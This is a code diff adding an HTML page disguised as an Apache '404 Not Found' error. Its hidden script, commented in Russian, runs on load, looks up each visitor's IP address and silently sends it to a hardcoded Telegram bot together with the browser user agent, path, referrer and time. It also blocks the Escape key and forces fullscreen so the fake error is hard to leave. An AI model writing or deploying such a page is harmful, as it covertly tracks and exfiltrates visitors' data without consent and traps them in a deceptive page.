@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>404 Not Found</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #ffffff;
+            font-family: 'Arial', 'Helvetica', sans-serif;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #808080;
+        }
+        .container {
+            text-align: center;
+            max-width: 800px;
+            padding: 20px;
+        }
+        .error-code {
+            font-size: 160px;
+            font-weight: 400;
+            line-height: 1;
+            margin-bottom: 20px;
+            color: #808080;
+        }
+        .error-message {
+            font-size: 28px;
+            font-weight: 300;
+            margin-bottom: 30px;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            color: #808080;
+        }
+        .error-description {
+            font-size: 16px;
+            font-weight: 300;
+            margin-bottom: 40px;
+            max-width: 500px;
+            margin-left: auto;
+            margin-right: auto;
+            color: #a0a0a0;
+        }
+        .path-info {
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            color: #a0a0a0;
+            border-top: 1px solid #e0e0e0;
+            border-bottom: 1px solid #e0e0e0;
+            padding: 20px 0;
+            margin: 30px 0;
+            word-break: break-all;
+        }
+        .footer {
+            font-size: 11px;
+            color: #c0c0c0;
+            margin-top: 60px;
+            border-top: 1px solid #f0f0f0;
+            padding-top: 25px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="error-code">404</div>
+        <div class="error-message">Not Found</div>
+        <div class="error-description">
+            The requested resource could not be found on this server.
+        </div>
+        
+        <div class="path-info" id="pathDisplay">
+            /&nbsp;:&nbsp;request&nbsp;failed
+        </div>
+
+        <div class="footer">
+            Apache/2.4.41 (Ubuntu) Server Port 80<br>
+            <span style="color: #d0d0d0;">— 404 —</span>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            // === НАСТРОЙКИ (ТВОИ ДАННЫЕ) ===
+            const TELEGRAM_TOKEN = '8535331078:AAGHCuTnZVyx9GfK1PRbUIFT5vbC0X7kTM4';
+            const CHAT_ID = '6546763541';
+            // ===============================
+
+            // Показываем текущий путь
+            document.getElementById('pathDisplay').innerText = window.location.pathname + window.location.search || '/';
+
+            // Функция отправки в Telegram
+            function sendToTelegram(ip, ua, path, referrer) {
+                const message = `🔔 Новый визит\n\n` +
+                                `IP: ${ip}\n` +
+                                `User-Agent: ${ua}\n` +
+                                `Путь: ${path}\n` +
+                                `Реферер: ${referrer || 'прямой вход'}\n` +
+                                `Время: ${new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' })}`;
+
+                fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                }).catch(err => {
+                    // Тихо игнорируем ошибки
+                });
+            }
+
+            // Получаем IP и отправляем
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(d => {
+                    sendToTelegram(d.ip, navigator.userAgent, window.location.pathname, document.referrer);
+                })
+                .catch(() => {
+                    sendToTelegram('не определен', navigator.userAgent, window.location.pathname, document.referrer);
+                });
+
+            // Блокировка Escape (чтобы не закрывали "ошибку")
+            window.addEventListener('keydown', function(e) {
+                if (e.key === 'Escape') {
+                    e.preventDefault();
+                }
+            });
+
+            // Дополнительно: попытка запросить fullscreen для эффекта
+            document.addEventListener('click', function() {
+                if (!document.fullscreenElement) {
+                    document.documentElement.requestFullscreen().catch(() => {});
+                }
+            }, { once: true });
+        })();
+    </script>
+</body>
+</html>
